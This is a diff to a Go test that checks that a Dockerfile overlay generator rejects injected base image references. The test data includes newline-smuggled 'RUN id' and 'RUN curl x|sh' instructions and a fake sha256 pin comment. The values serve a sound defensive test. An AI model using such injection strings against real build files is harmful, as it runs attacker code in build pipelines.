@@ -193,6 +193,18 @@ func TestOverlayDockerfileRejectsInjection(t *testing.T) {
 			t.Errorf("%s: expected an error, got:\n%s", tc.name, df)
 		}
 	}
+	// The base reference is re-checked too (#165): a newline would add an
+	// instruction, and "#@sha256:..." would make it look pinned.
+	for _, ref := range []string{
+		"img:1\nRUN id",
+		"evil/img:latest\nRUN curl x|sh\n#@sha256:" + strings.Repeat("0", 64),
+		"img:1 AS x",
+		"Img:1",
+	} {
+		if df, err := overlayDockerfile(ref, []overlayEntry{{local: "f", dest: "/etc/f"}}, nil, '\\'); err == nil {
+			t.Errorf("base %q: expected an error, got:\n%s", ref, df)
+		}
+	}
 }
 
 // The overlay mode goes into the build-context tar header (not a RUN chmod
